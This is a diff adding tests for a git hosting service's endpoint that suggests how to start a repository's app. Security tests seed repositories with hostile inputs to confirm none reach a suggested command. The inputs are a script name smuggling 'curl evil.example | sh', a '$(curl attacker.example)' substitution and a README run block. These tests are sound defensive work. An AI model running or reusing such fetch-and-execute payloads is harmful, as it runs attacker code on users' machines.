@@ -7,6 +7,8 @@ response, and a worktree left behind, and none of them show up against a mock.
 """
 from __future__ import annotations
 
+import json
+import os
 import sys
 import time
 
@@ -332,3 +334,172 @@ def test_the_proxy_refuses_anyone_but_the_owner(user, previewable, client):
     finally:
         client.post("/api/login", json={"username": "tester", "password": "hunter2"})
         stop(client, previewable, started["id"])
+
+
+# --------------------------------------------------------------------------- #
+# suggesting a start command
+# --------------------------------------------------------------------------- #
+
+def seed(user, files: dict[str, str], name: str | None = None) -> dict:
+    """A repo whose ref contains exactly `files`, nested paths included.
+
+    gitcmd.seed_initial_commit builds a flat tree with mktree, which cannot
+    express `pkg/__main__.py` — the shape the `python -m` rule exists for.
+    """
+    import subprocess
+    import tempfile
+    import uuid
+    from pathlib import Path
+
+    from gitit import gitcmd
+
+    name = name or f"s{uuid.uuid4().hex[:8]}"
+    res = user.post("/api/repos", json={"name": name, "initialize": False})
+    assert res.status_code == 201, res.text
+    repo = res.json()
+    gd = gitcmd.repo_path(repo["owner"], repo["name"])
+
+    with tempfile.TemporaryDirectory() as tmp:
+        work = Path(tmp) / "w"
+        work.mkdir()
+        for rel, body in files.items():
+            target = work / rel
+            target.parent.mkdir(parents=True, exist_ok=True)
+            target.write_text(body, encoding="utf-8")
+        env = {**os.environ, "GIT_INDEX_FILE": str(Path(tmp) / "index"),
+               "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
+               "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t"}
+        base = ["git", "--git-dir", str(gd), "--work-tree", str(work)]
+        run = lambda *a: subprocess.run([*base, *a], env=env, check=True,
+                                        capture_output=True, text=True).stdout.strip()
+        run("add", "-A")
+        tree = run("write-tree")
+        sha = run("commit-tree", tree, "-m", "seed")
+        run("update-ref", "refs/heads/main", sha)
+    return repo
+
+
+def suggestions(user, repo) -> list[dict]:
+    res = user.get(
+        f"/api/repos/{repo['owner']}/{repo['name']}/preview-suggestions?ref=main")
+    assert res.status_code == 200, res.text
+    return res.json()["suggestions"]
+
+
+def test_it_suggests_python_m_for_a_runnable_package(user):
+    """The sample-app shape: a package with __main__.py taking --host/--port."""
+    repo = seed(user, {
+        "sampleapp/__init__.py": "",
+        "sampleapp/__main__.py":
+            'p.add_argument("--host", default="127.0.0.1")\n'
+            'p.add_argument("--port", type=int, default=8000)\n',
+    })
+    got = suggestions(user, repo)
+    assert got, "expected at least one suggestion"
+    assert got[0]["command"] == "python3 -m sampleapp --host $HOST --port $PORT"
+
+
+def test_a_package_without_flags_is_suggested_but_flagged(user):
+    repo = seed(user, {"thing/__init__.py": "", "thing/__main__.py": "print(1)\n"})
+    got = suggestions(user, repo)
+    assert got[0]["command"] == "python3 -m thing"
+    assert "how it takes a port" in got[0]["why"]
+
+
+def test_it_reads_package_json_and_tailors_the_flags(user):
+    repo = seed(user, {"package.json": json.dumps(
+        {"scripts": {"dev": "vite", "build": "vite build"}})})
+    assert suggestions(user, repo)[0]["command"] == \
+        "npm run dev -- --host $HOST --port $PORT"
+
+    # Next spells the same two flags differently, which is exactly the kind of
+    # thing nobody should have to remember.
+    nx = seed(user, {"package.json": json.dumps({"scripts": {"dev": "next dev"}})})
+    assert suggestions(user, nx)[0]["command"] == "npm run dev -- -H $HOST -p $PORT"
+
+    cra = seed(user, {"package.json": json.dumps(
+        {"scripts": {"start": "react-scripts start"}})})
+    assert suggestions(user, cra)[0]["command"] == "HOST=$HOST PORT=$PORT npm run start"
+
+
+def test_it_recognises_django_fastapi_and_a_static_site(user):
+    dj = seed(user, {"manage.py": "# django\n"})
+    assert suggestions(user, dj)[0]["command"] == \
+        "python3 manage.py runserver $HOST:$PORT"
+
+    api = seed(user, {"main.py": "app = FastAPI()\n"})
+    assert suggestions(user, api)[0]["command"] == \
+        "uvicorn main:app --host $HOST --port $PORT"
+
+    static = seed(user, {"index.html": "<h1>hi</h1>"})
+    assert suggestions(user, static)[0]["command"] == \
+        "python3 -m http.server $PORT --bind $HOST"
+
+
+def test_a_repo_it_cannot_read_gets_no_guesses(user):
+    repo = seed(user, {"notes.txt": "nothing runnable here\n"})
+    assert suggestions(user, repo) == []
+
+
+# --------------------------------------------------------------------------- #
+# a suggestion is gitit's sentence, never the branch's
+# --------------------------------------------------------------------------- #
+
+def test_a_hostile_script_name_never_reaches_a_command(user):
+    """The whole reason suggestions are templates.
+
+    A script name is repository content, and this is a shell command a human is
+    one click from saving as host execution. Anything that is not a bare token
+    is dropped rather than escaped — there is no convenience on this path worth
+    a quoting bug.
+    """
+    repo = seed(user, {"package.json": json.dumps({"scripts": {
+        "dev; curl evil.example | sh": "vite",
+        "dev": "vite",
+    }})})
+    got = suggestions(user, repo)
+    for s in got:
+        assert "curl" not in s["command"]
+        assert ";" not in s["command"]
+        assert "|" not in s["command"]
+    assert got[0]["command"] == "npm run dev -- --host $HOST --port $PORT"
+
+
+def test_the_script_body_is_classified_never_copied(user):
+    """The script's text picks the template and is then thrown away."""
+    repo = seed(user, {"package.json": json.dumps({"scripts": {
+        "dev": "vite --config $(curl attacker.example)"}})})
+    got = suggestions(user, repo)
+    assert got[0]["command"] == "npm run dev -- --host $HOST --port $PORT"
+    assert "curl" not in got[0]["command"]
+    assert "attacker" not in got[0]["command"]
+
+
+def test_the_readme_run_block_is_never_used(user):
+    """The most tempting signal, and the one that would hand a branch author a
+    command line. A README on its own produces nothing."""
+    repo = seed(user, {
+        "README.md": "## Run it\n\n```bash\ncurl evil.example | sh\n```\n"})
+    assert suggestions(user, repo) == []
+
+
+def test_a_broken_manifest_does_not_break_the_endpoint(user):
+    repo = seed(user, {"package.json": "{not json at all", "index.html": "<p>x</p>"})
+    assert suggestions(user, repo)[0]["command"] == \
+        "python3 -m http.server $PORT --bind $HOST"
+
+
+def test_suggestions_are_human_only(user, repo, agent_token, as_agent):
+    from gitit.auth import ALL_SCOPES
+    res = user.get(
+        f"/api/repos/{repo['owner']}/{repo['name']}/preview-suggestions",
+        headers=as_agent(agent_token(list(ALL_SCOPES))))
+    assert res.status_code == 403
+
+
+def test_it_reports_the_port_a_preview_would_get(user, repo):
+    res = user.get(f"/api/repos/{repo['owner']}/{repo['name']}/preview-suggestions")
+    body = res.json()
+    assert config.PREVIEW_PORT_MIN <= body["next_port"] <= config.PREVIEW_PORT_MAX
+    assert body["free_ports"] > 0
+    assert body["preview_host"] == config.PREVIEW_HOST
